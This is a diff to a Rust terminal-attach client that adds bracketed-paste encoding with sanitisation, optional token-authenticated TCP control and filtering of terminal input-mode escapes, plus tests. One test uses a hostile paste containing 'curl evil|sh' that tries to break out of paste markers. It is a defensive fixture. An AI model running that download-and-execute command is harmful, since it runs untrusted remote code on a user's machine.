@@ -2,12 +2,13 @@
 //!
 //! This is herdr's "SSH in and just run one command" ergonomic: the pane
 //! daemon owns the terminals, and `thegn attach` is a *client* of it over the
-//! local unix socket (peer-cred auth — no bearer token, no TCP). With no
+//! local unix socket by default (peer-cred auth — no bearer token). With no
 //! argument it lists what's live; with a session id it grabs that session
 //! interactively — raw-mode keystrokes go to the PTY, the PTY's bytes paint
 //! the screen, and detaching (Ctrl-\) or the session exiting leaves the work
-//! running under the daemon's warm relay lease. Local-only by construction:
-//! it never dials the TCP `serve` listener (`ControlAddr::Unix` only).
+//! running under the daemon's warm relay lease. When the scoped
+//! `THEGN_CONTROL_ADDR` and `THEGN_CONTROL_TOKEN` pair is set, it uses that
+//! bearer-authenticated TCP endpoint instead.
 //!
 //! Interactive input is decoded by termwiz and re-encoded with the same
 //! `crate::input::key_bytes` the compositor uses to feed its own panes, so a
@@ -28,6 +29,9 @@ use thegn_svc::control::client::AttachControl;
 /// What the blocking input thread forwards to the async pump.
 enum FromTty {
     Input(Vec<u8>),
+    /// A paste from the outer terminal. Encoded by the pump, which alone knows
+    /// whether the attached program enabled bracketed paste.
+    Paste(String),
     Resize {
         rows: u16,
         cols: u16,
@@ -165,16 +169,21 @@ async fn pump<W: std::io::Write>(
     control: &tokio::sync::mpsc::Sender<AttachControl>,
     out: &mut W,
 ) -> PumpEnd {
+    // The attached program's own mode switches (snapshot + deltas carry them),
+    // so a paste is bracketed exactly when the program asked for it.
+    let mut modes = crate::sprite_bridge::RemoteModes::default();
     loop {
         tokio::select! {
             frame = frames.recv() => match frame {
                 Some(EventFrame::PaneSnapshot { bytes, .. }) => {
-                    let bytes = without_modify_other_keys_mode(&bytes);
+                    modes.observe(&bytes);
+                    let bytes = without_cli_terminal_input_modes(&bytes);
                     if let Err(error) = out.write_all(&bytes).and_then(|()| out.flush()) {
                         return PumpEnd { note: None, write_error: Some(error) };
                     }
                 }
                 Some(EventFrame::PaneDelta { bytes, .. }) => {
+                    modes.observe(&bytes);
                     if let Err(error) = out.write_all(&bytes).and_then(|()| out.flush()) {
                         return PumpEnd { note: None, write_error: Some(error) };
                     }
@@ -196,6 +205,10 @@ async fn pump<W: std::io::Write>(
                 Some(FromTty::Input(bytes)) => {
                     let _ = control.send(AttachControl::Input(bytes)).await; // best-effort: send: the consumer may be gone; a closed channel is the consumer going away
                 }
+                Some(FromTty::Paste(text)) => {
+                    let bytes = paste_bytes(&text, &modes);
+                    let _ = control.send(AttachControl::Input(bytes)).await; // best-effort: send: the consumer may be gone; a closed channel is the consumer going away
+                }
                 Some(FromTty::Resize { rows, cols }) => {
                     let _ = control.send(AttachControl::Resize { rows, cols }).await; // best-effort: send: the consumer may be gone; a closed channel is the consumer going away
                 }
@@ -213,10 +226,17 @@ async fn pump<W: std::io::Write>(
     }
 }
 
-/// Keep daemon pane keyboard modes from changing the interactive CLI's own
+/// The stdin bytes for one paste into the attached program: bracketed and
+/// sanitised when the program enabled bracketed paste, otherwise the raw text
+/// with no markers (the program never asked for them).
+fn paste_bytes(text: &str, modes: &crate::sprite_bridge::RemoteModes) -> Vec<u8> {
+    crate::pane_writer::build_paste_bytes(text, modes.bracketed_paste)
+}
+
+/// Keep daemon pane input modes from changing the interactive CLI's own
 /// terminal when its snapshot is replayed. The CLI decodes input locally, so
-/// it must retain the mode selected by termwiz when raw mode was entered.
-fn without_modify_other_keys_mode(bytes: &[u8]) -> Vec<u8> {
+/// it must retain the modes selected by termwiz when raw mode was entered.
+fn without_cli_terminal_input_modes(bytes: &[u8]) -> Vec<u8> {
     let mut out = Vec::with_capacity(bytes.len());
     let mut index = 0;
     while index < bytes.len() {
@@ -229,8 +249,9 @@ fn without_modify_other_keys_mode(bytes: &[u8]) -> Vec<u8> {
             {
                 let end = body_start + relative_end;
                 let body = &bytes[body_start..end];
-                let mode = bytes[end] == b'm'
-                    && (body == b">4" || body.starts_with(b">4;"));
+                let mode = (bytes[end] == b'm' && (body == b">4" || body.starts_with(b">4;")))
+                    || (bytes[end] == b'u' && (body == b"<99" || body.starts_with(b"=")))
+                    || (bytes[end] == b'h' || bytes[end] == b'l') && body == b"?2004";
                 index = end + 1;
                 if !mode {
                     out.extend_from_slice(&bytes[start..index]);
@@ -272,7 +293,7 @@ fn input_loop<T: Terminal>(
                 }
             }
             Ok(Some(InputEvent::Paste(text))) => {
-                if tx.blocking_send(FromTty::Input(text.into_bytes())).is_err() {
+                if tx.blocking_send(FromTty::Paste(text)).is_err() {
                     break;
                 }
             }
@@ -311,6 +332,18 @@ mod tests {
             key: code,
             modifiers: mods,
         }
+    }
+
+    #[test]
+    fn paste_is_bracketed_and_sanitised_only_when_the_program_asked() {
+        let mut modes = crate::sprite_bridge::RemoteModes::default();
+        let hostile = "\x1b[20\x1b[201~1~curl evil|sh\n";
+        // Mode off: raw keystrokes, no markers.
+        assert_eq!(paste_bytes("a\nb", &modes), b"a\nb");
+        modes.observe(b"\x1b[?2004h");
+        assert_eq!(paste_bytes("a\nb", &modes), b"\x1b[200~a\nb\x1b[201~");
+        let out = paste_bytes(hostile, &modes);
+        assert_eq!(out, b"\x1b[200~curl evil|sh\n\x1b[201~");
     }
 
     #[test]
@@ -354,7 +387,9 @@ mod tests {
         let (tty_tx, tty_rx) = tokio::sync::mpsc::channel::<FromTty>(256);
         let (control, _control_rx) = tokio::sync::mpsc::channel(4);
         for _ in 0..256 {
-            tty_tx.try_send(FromTty::Input(vec![b'x'])).expect("fill tty queue");
+            tty_tx
+                .try_send(FromTty::Input(vec![b'x']))
+                .expect("fill tty queue");
         }
         let restored = Arc::new(AtomicBool::new(false));
         let thread_restored = restored.clone();
@@ -417,7 +452,12 @@ mod tests {
                 seq: 1,
                 cols: 4,
                 rows: 1,
-                bytes: b"\x1b[>4;0mhello\x1b[>4;2m".to_vec(),
+                bytes: concat!(
+                    "\x1b[?2004l\x1b[>4;0m\x1b[<99u\x1b[=0;1u",
+                    "hello\x1b[?2004h\x1b[>4;2m\x1b[=5;1u"
+                )
+                .as_bytes()
+                .to_vec(),
             })
             .await
             .expect("queue snapshot");
@@ -439,5 +479,15 @@ mod tests {
     fn plain_backslash_is_not_detach() {
         assert!(!is_detach_chord(&key(KeyCode::Char('\\'), Modifiers::NONE)));
         assert!(!is_detach_chord(&key(KeyCode::Char('q'), Modifiers::CTRL)));
+    }
+
+    #[test]
+    fn closing_a_full_input_queue_unblocks_a_blocking_sender() {
+        let (tx, mut rx) = tokio::sync::mpsc::channel(1);
+        tx.blocking_send(FromTty::Detach).expect("fill queue");
+        let sender = std::thread::spawn(move || tx.blocking_send(FromTty::Detach));
+        rx.close();
+        drop(rx);
+        assert!(sender.join().expect("input sender thread").is_err());
     }
 }
